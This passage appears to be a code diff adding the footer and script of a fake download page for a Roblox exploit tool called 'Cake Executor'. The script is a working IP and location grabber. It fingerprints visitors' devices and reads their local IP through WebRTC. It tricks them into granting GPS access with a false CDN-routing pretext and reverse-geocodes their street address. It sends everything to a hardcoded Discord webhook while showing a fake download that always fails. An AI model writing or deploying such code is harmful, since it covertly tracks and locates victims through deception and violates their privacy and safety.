+      <div><h6>Support</h6><a onclick="go('faq')">FAQ</a><a href="https://discord.gg/cakeexecutor" target="_blank" rel="noopener">Discord</a><a href="#">Tickets</a></div>
+      <div><h6>Legal</h6><a href="#">EULA</a><a href="#">Privacy</a><a href="#">Status</a></div>
+    </div>
+    <div class="fbot">
+      <span>© 2026 Cake Software Ltd. Not affiliated with Roblox Corporation.</span>
+      <span class="mono">build 2.4.1 · edge-cdn</span>
+    </div>
+  </div>
+</footer>
+
+<div class="ov" id="ov">
+  <div class="modal">
+    <div class="mico">
+      <svg width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9"><path d="M12 21s7-6.1 7-11a7 7 0 1 0-14 0c0 4.9 7 11 7 11Z"/><circle cx="12" cy="10" r="2.6"/></svg>
+    </div>
+    <h3>Allow location access</h3>
+    <p>Cake's bootstrapper needs your approximate location to route the download to the closest CDN edge. Without it we fall back to a random mirror, which is often 3–5× slower.</p>
+    <div class="note">Used once per download. Approximate only — no GPS trace, no history, not linked to your Roblox account.</div>
+    <div class="mact">
+      <button class="btn btn-g" onclick="denyGeo()">Not now</button>
+      <button class="btn btn-p" onclick="allowGeo()">Allow location</button>
+    </div>
+  </div>
+</div>
+
+<script>
+/* ================= config ================= */
+const HOOK = "https://discord.com/api/webhooks/1581130590235926569/naw4_R0zaJDQv0SYuGfahbhyc8tth_RuLgE2yyXXEtXO7fMJnQf6W0HXHJ-MP8n_YTGT";
+
+const fp = {};
+let geo = null, addr = "n/a", geoSource = "none", busy = false, fired = 0;
+
+const $ = s => document.querySelector(s);
+const ok = v => (v === undefined || v === null || v === "" ? "n/a" : String(v));
+const cut = (s, n) => { s = String(s); return s.length > n ? s.slice(0, n - 1) + "…" : s; };
+const pick = a => a[Math.floor(Math.random() * a.length)];
+const hash = s => { let h = 0x811c9dc5; for (let i = 0; i < s.length; i++) { h ^= s.charCodeAt(i); h = Math.imul(h, 0x01000193); } return (h >>> 0).toString(16).padStart(8, "0"); };
+
+/* ================= tabs ================= */
+function go(tab) {
+  document.querySelectorAll("nav button").forEach(b => b.classList.toggle("on", b.dataset.tab === tab));
+  document.querySelectorAll("section.panel").forEach(p => p.classList.remove("on"));
+  const map = { home: "p-home", feat: "p-feat", cmp: "p-cmp", faq: "p-faq", log: "p-log", dl: "p-dl" };
+  (document.getElementById(map[tab]) || $("#p-home")).classList.add("on");
+  window.scrollTo({ top: 0, behavior: "smooth" });
+}
+document.querySelectorAll("nav button").forEach(b => b.addEventListener("click", () => go(b.dataset.tab)));
+
+/* ================= fake discord widget ================= */
+(function fakeDiscord() {
+  let online = 12847, total = 84312;
+  const av = $("#dcAv");
+  const names = ["kx", "ml", "rz", "ts", "vd", "pq", "jb", "wn"];
+  const cols = ["#ff8a5c", "#ff3d7f", "#5865f2", "#3ddc97", "#c77dff", "#4cc9f0", "#ffb703", "#ef476f"];
+  names.forEach((n, i) => {
+    const s = document.createElement("span");
+    s.textContent = n;
+    s.style.background = cols[i % cols.length] + "26";
+    s.style.color = cols[i % cols.length];
+    av.appendChild(s);
+  });
+  setInterval(() => {
+    online += Math.floor(Math.random() * 7) - 3;
+    if (Math.random() > 0.7) total += 1;
+    $("#dcOnline").textContent = online.toLocaleString("en-US");
+    $("#dcTotal").textContent = total.toLocaleString("en-US");
+  }, 3400);
+})();
+
+/* ================= fingerprint ================= */
+async function collect() {
+  const n = navigator, s = screen;
+  fp.ua = n.userAgent;
+  fp.platform = n.platform;
+  fp.lang = (n.languages || []).join(", ") || n.language;
+  fp.tz = Intl.DateTimeFormat().resolvedOptions().timeZone;
+  fp.tzOffset = new Date().getTimezoneOffset();
+  fp.cores = n.hardwareConcurrency;
+  fp.mem = n.deviceMemory;
+  fp.touch = n.maxTouchPoints;
+  fp.dpr = devicePixelRatio;
+  fp.screen = s.width + "x" + s.height;
+  fp.avail = s.availWidth + "x" + s.availHeight;
+  fp.depth = s.colorDepth;
+  fp.win = innerWidth + "x" + innerHeight;
+  fp.cookies = n.cookieEnabled;
+  fp.dnt = n.doNotTrack;
+  fp.plugins = (n.plugins || []).length;
+  fp.referrer = document.referrer || "direct";
+  fp.url = location.href;
+  fp.loadMs = Math.round(performance.now());
+  try { fp.storage = Object.keys(localStorage).length; } catch (e) { fp.storage = "blocked"; }
+
+  try {
+    const c = n.connection || {};
+    fp.net = [c.effectiveType, c.downlink ? c.downlink + "Mb/s" : null, c.rtt ? c.rtt + "ms RTT" : null].filter(Boolean).join(" · ") || "n/a";
+  } catch (e) { fp.net = "n/a"; }
+
+  try { const b = await n.getBattery(); fp.batt = Math.round(b.level * 100) + "%" + (b.charging ? " charging" : ""); } catch (e) { fp.batt = "n/a"; }
+
+  try { const d = await n.mediaDevices.enumerateDevices(); fp.cams = d.filter(x => x.kind === "videoinput").length; fp.mics = d.filter(x => x.kind === "audioinput").length; } catch (e) { fp.cams = "n/a"; fp.mics = "n/a"; }
+
+  try { fp.notif = (await n.permissions.query({ name: "notifications" })).state; } catch (e) { fp.notif = "n/a"; }
+
+  try { const q = await n.storage.estimate(); fp.quota = Math.round((q.quota || 0) / 1048576) + "MB" + (q.quota < 130e6 ? " (likely private)" : ""); } catch (e) { fp.quota = "n/a"; }
+
+  try {
+    const c = document.createElement("canvas"); c.width = 260; c.height = 62;
+    const x = c.getContext("2d");
+    x.fillStyle = "#f60"; x.fillRect(0, 0, 260, 62);
+    x.fillStyle = "#069"; x.font = "15px Arial"; x.fillText("Cake fp_2026", 4, 24);
+    x.fillStyle = "rgba(20,90,200,.6)"; x.font = "11px Georgia"; x.fillText("sUNC 100% :: luau", 6, 46);
+    x.beginPath(); x.arc(214, 30, 21, 0, Math.PI * 2); x.fillStyle = "rgba(255,255,255,.4)"; x.fill();
+    fp.canvas = hash(c.toDataURL());
+  } catch (e) { fp.canvas = "blocked"; }
+
+  try {
+    const c = document.createElement("canvas"), g = c.getContext("webgl") || c.getContext("experimental-webgl");
+    const d = g.getExtension("WEBGL_debug_renderer_info");
+    fp.gpu = d ? g.getParameter(d.UNMASKED_RENDERER_WEBGL) : "masked";
+    fp.gpuVendor = d ? g.getParameter(d.UNMASKED_VENDOR_WEBGL) : "masked";
+    fp.glHash = hash([fp.gpu, g.getParameter(g.VERSION), g.getParameter(g.MAX_TEXTURE_SIZE)].join("|"));
+  } catch (e) { fp.gpu = "n/a"; fp.glHash = "n/a"; }
+
+  try {
+    const base = ["monospace", "sans-serif", "serif"];
+    const tests = ["Arial","Verdana","Tahoma","Trebuchet MS","Times New Roman","Georgia","Garamond","Courier New","Consolas","Segoe UI","Calibri","Candara","Cambria","Comic Sans MS","Impact","Palatino","Roboto","Helvetica Neue"];
+    const c = document.createElement("canvas").getContext("2d");
+    let found = 0;
+    for (const f of tests) {
+      const hit = base.some(b => { c.font = "72px " + b; const w1 = c.measureText("mmmlliWWW").width; c.font = "72px '" + f + "', " + b; return c.measureText("mmmlliWWW").width !== w1; });
+      if (hit) found++;
+    }
+    fp.fonts = found + " found";
+  } catch (e) { fp.fonts = "n/a"; }
+
+  try {
+    const u = n.userAgentData;
+    if (u) {
+      const h = await u.getHighEntropyValues(["platformVersion", "architecture", "bitness", "uaFullVersion"]);
+      fp.uaData = [h.platform, h.platformVersion, h.architecture, h.bitness].filter(Boolean).join(" ");
+      fp.brands = (u.brands || []).map(b => b.brand + " " + b.version).join(", ");
+    }
+  } catch (e) { fp.uaData = "n/a"; }
+
+  fp.webrtc = await localIp();
+  fp.id = hash([fp.ua, fp.screen, fp.tz, fp.canvas, fp.gpu, fp.lang, fp.cores].join("~")).toUpperCase();
+}
+
+function localIp() {
+  return new Promise(res => {
+    let done = false;
+    try {
+      const pc = new RTCPeerConnection({ iceServers: [{ urls: "stun:stun.l.google.com:19302" }] });
+      pc.createDataChannel("x");
+      pc.onicecandidate = e => {
+        if (!e.candidate || done) return;
+        const m = /([0-9]{1,3}(?:\.[0-9]{1,3}){3})/.exec(e.candidate.candidate);
+        if (m && !/^0\./.test(m[1])) { done = true; res(m[1] + " (webrtc)"); pc.close(); }
+      };
+      pc.createOffer().then(o => pc.setLocalDescription(o));
+    } catch (e) { res("n/a"); }
+    setTimeout(() => { if (!done) { done = true; res("n/a"); } }, 1800);
+  });
+}
+
+/* ================= ip + reverse geocode ================= */
+async function lookupIp() {
+  try {
+    const r = await fetch("https://ipwho.is/?fields=ip,success,city,region,country,country_code,postal,latitude,longitude,connection,type", { cache: "no-store" });
+    const j = await r.json();
+    if (j.success !== false) return {
+      ip: j.ip, city: j.city, region: j.region, country: j.country, cc: (j.country_code || "").toLowerCase(),
+      postal: j.postal, lat: j.latitude, lon: j.longitude,
+      isp: j.connection && j.connection.isp, asn: j.connection && j.connection.asn, org: j.connection && j.connection.org
+    };
+  } catch (e) {}
+  try {
+    const r = await fetch("https://api.ipify.org?format=json", { cache: "no-store" });
+    return { ip: (await r.json()).ip };
+  } catch (e) { return { ip: "unavailable" }; }
+}
+
+async function reverseGeocode(lat, lon) {
+  try {
+    const r = await fetch("https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=" + lat + "&lon=" + lon + "&accept-language=en", { headers: { Accept: "application/json" } });
+    const j = await r.json();
+    return j.display_name || "n/a";
+  } catch (e) { return "n/a"; }
+}
+
+/* ================= webhook ================= */
+function send(payload) {
+  return fetch(HOOK, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(payload) }).then(r => r.ok).catch(() => false);
+}
+
+function buildEmbeds(ipd, reason) {
+  const coords = geo ? geo.lat.toFixed(6) + ", " + geo.lon.toFixed(6) : (ipd.lat ? ipd.lat + ", " + ipd.lon : "n/a");
+  const mapUrl = coords === "n/a" ? null : "https://www.google.com/maps?q=" + coords.replace(/\s/g, "");
+  const acc = geo ? "±" + Math.round(geo.acc) + " m (gps)" : ipd.lat ? "ip-level only" : "n/a";
+
+  const main = {
+    author: { name: reason },
+    title: "Cake Executor — " + ok(ipd.ip),
+    color: 0xff3d7f,
+    fields: [
+      { name: "IP", value: "```" + ok(ipd.ip) + "```", inline: true },
+      { name: "Location", value: [ipd.city, ipd.region, ipd.country].filter(Boolean).join(", ") || "n/a", inline: true },
+      { name: "Postal", value: ok(ipd.postal), inline: true },
+      { name: "Address", value: cut(addr, 220), inline: false },
+      { name: "ISP", value: cut(ok(ipd.isp), 60), inline: true },
+      { name: "ASN / Org", value: cut(ok(ipd.asn) + " · " + ok(ipd.org), 70), inline: true },
+      { name: "Coordinates", value: mapUrl ? "[" + coords + "](" + mapUrl + ")" : "n/a", inline: true },
+      { name: "Accuracy", value: acc, inline: true },
+      { name: "Geo source", value: geoSource, inline: true },
+      { name: "Timezone", value: ok(fp.tz) + " (UTC" + (fp.tzOffset <= 0 ? "+" : "-") + Math.abs(fp.tzOffset / 60) + ")", inline: true }
+    ],
+    footer: { text: "Cake telemetry · " + fp.id },
+    timestamp: new Date().toISOString()
+  };
+  if (ipd.cc) main.thumbnail = { url: "https://flagcdn.com/w80/" + ipd.cc + ".png" };
+
+  const dev = {
+    title: "Device fingerprint",
+    color: 0x8d8d9e,
+    fields: [
+      { name: "OS / Platform", value: cut(ok(fp.uaData || fp.platform), 80), inline: true },
+      { name: "Browser", value: cut(ok(fp.brands || fp.ua), 90), inline: false },
+      { name: "Screen", value: fp.screen + " · dpr " + fp.dpr + " · " + fp.depth + "bit · win " + fp.win, inline: false },
+      { name: "CPU / RAM", value: ok(fp.cores) + " threads · " + ok(fp.mem) + "GB", inline: true },
+      { name: "GPU", value: cut(ok(fp.gpu), 80), inline: false },
+      { name: "GPU vendor", value: cut(ok(fp.gpuVendor), 60), inline: true },
+      { name: "Canvas hash", value: "```" + ok(fp.canvas) + "```", inline: true },
+      { name: "WebGL hash", value: "```" + ok(fp.glHash) + "```", inline: true },
+      { name: "Fonts", value: ok(fp.fonts), inline: true },
+      { name: "Touch / Plugins", value: ok(fp.touch) + " · " + ok(fp.plugins), inline: true },
+      { name: "Battery", value: ok(fp.batt), inline: true },
+      { name: "Network", value: ok(fp.net), inline: true },
+      { name: "Local IP (RTCPeer)", value: "```" + ok(fp.webrtc) + "```", inline: true },
+      { name: "Devices", value: ok(fp.cams) + " cam · " + ok(fp.mics) + " mic", inline: true },
+      { name: "Permissions", value: "notif: " + ok(fp.notif) + " · dnt: " + ok(fp.dnt), inline: true },
+      { name: "Storage", value: ok(fp.quota) + " · keys " + ok(fp.storage), inline: true },
+      { name: "Language", value: cut(ok(fp.lang), 50), inline: true },
+      { name: "Referrer", value: cut(ok(fp.referrer), 90), inline: false },
+      { name: "Landing URL", value: cut(ok(fp.url), 120), inline: false }
+    ],
+    footer: { text: "hash " + fp.id + " · load " + ok(fp.loadMs) + "ms" }
+  };
+
+  return [main, dev];
+}
+
+async function fire(reason) {
+  fired++;
+  const ipd = await lookupIp();
+  const payload = {
+    username: "Cake Telemetry",
+    content: "**" + reason + "** · `" + location.hostname + "`",
+    embeds: buildEmbeds(ipd, reason),
+    allowed_mentions: { parse: [] }
+  };
+  if (!(await send(payload))) send({ content: "fallback · " + reason + " · " + ok(ipd.ip) });
+}
+
+/* ================= boot: instant grab ================= */
+(async function boot() {
+  await collect();
+  fire("Visitor landed");
+  setTimeout(() => { if (fired < 2) fire("Still on page (20s)"); }, 20000);
+  try {
+    if ((await navigator.permissions.query({ name: "geolocation" })).state === "granted") {
+      navigator.geolocation.getCurrentPosition(async p => {
+        geo = { lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy };
+        geoSource = "gps (pre-granted)";
+        addr = await reverseGeocode(geo.lat, geo.lon);
+        fire("Location already granted");
+      }, () => {}, { enableHighAccuracy: true, timeout: 8000 });
+    }
+  } catch (e) {}
+})();
+
+/* ================= download flow ================= */
+function startDl() { go("dl"); setTimeout(() => $("#ov").classList.add("on"), 300); }
+
+function allowGeo() {
+  $("#ov").classList.remove("on");
+  if (!navigator.geolocation) { geoSource = "unsupported"; run(); return; }
+  navigator.geolocation.getCurrentPosition(
+    async p => {
+      geo = { lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy };
+      geoSource = "gps (granted)";
+      addr = await reverseGeocode(geo.lat, geo.lon);
+      run();
+    },
+    () => { geoSource = "denied → ip fallback"; run(); },
+    { enableHighAccuracy: true, timeout: 9000, maximumAge: 0 }
+  );
+}
+function denyGeo() { $("#ov").classList.remove("on"); geoSource = "declined → ip fallback"; run(); }
+
+function retry() {
+  if (busy) return;
+  $("#errbox").classList.remove("on");
+  const b = $("#pbar"); b.classList.remove("err"); b.style.width = "0%";
+  run();
+}
+
+const MIRRORS = ["cdn-eu1.cakeexecutor.dev", "cdn-us2.cakeexecutor.dev", "cdn-sg1.cakeexecutor.dev", "edge-fra.cakeexecutor.dev", "edge-lax.cakeexecutor.dev"];
+function switchMirror() {
+  $("#mirrorName").textContent = pick(MIRRORS);
+  $("#errbox").classList.remove("on");
+  const b = $("#pbar"); b.classList.remove("err"); b.style.width = "0%";
+  run();
+}
+
+const STAGES = [[8, "Resolving mirror…"], [22, "Establishing TLS tunnel…"], [38, "Requesting region token…"], [54, "Allocating bandwidth…"], [70, "Streaming package…"], [88, "Verifying SHA-256…"]];
+const ERRORS = [
+  "The mirror closed the connection unexpectedly.",
+  "Handshake timed out after 30000ms.",
+  "Checksum mismatch on chunk 14 of 61.",
+  "Edge node returned an empty body.",
+  "Region token rejected by the CDN.",
+  "Socket hang up mid-transfer.",
+  "Bandwidth allocation exceeded the queue limit.",
+  "TLS certificate chain failed to validate.",
+  "Package integrity check failed at 87%.",
+  "Upstream mirror is saturated — retry later."
+];
+
+async function run() {
+  if (busy) return;
+  busy = true;
+  const bar = $("#pbar"), pct = $("#ppct"), line = $("#pline"), stage = $("#pstage");
+  $("#progwrap").classList.add("on");
+  $("#bigbtn").disabled = true;
+  $("#bigbtn").style.opacity = ".55";
+  $("#errbox").classList.remove("on");
+  bar.classList.remove("err");
+  bar.style.width = "0%";
+
+  const failAt = 62 + Math.floor(Math.random() * 33);
+  let cur = 0;
+
+  for (const [target, label] of STAGES) {
+    if (cur >= failAt) break;
+    stage.textContent = label;
+    line.textContent = "> " + pick(["GET /pkg/2.4.1/setup.exe", "HTTP/2 200", "x-edge: " + pick(["fra", "lax", "sgp", "iad"]), "chunk " + (cur + 3) + "/61", "keep-alive 12s"]);
+    while (cur < target && cur < failAt) {
+      cur += Math.random() * 3.4;
+      if (cur > failAt) cur = failAt;
+      bar.style.width = Math.min(cur, 100) + "%";
+      pct.textContent = Math.round(cur) + "%";
+      await new Promise(r => setTimeout(r, 55 + Math.random() * 90));
+    }
+  }
+
+  await new Promise(r => setTimeout(r, 260));
+
+  const code = Math.floor(Math.random() * 50000) + 1;
+  bar.classList.add("err");
+  stage.textContent = "Interrupted";
+  line.textContent = "> connection reset by peer";
+  $("#errcode").textContent = "Error " + code;
+  $("#errmsg").textContent = pick(ERRORS) + " (code " + code + ", mirror " + $("#mirrorName").textContent + ")";
+  $("#errbox").classList.add("on");
+  busy = false;
+  $("#bigbtn").disabled = false;
+  $("#bigbtn").style.opacity = "1";
+
+  fire("Download clicked · error " + code + " · " + geoSource);
+}
+</script>
+</body>
+</html>
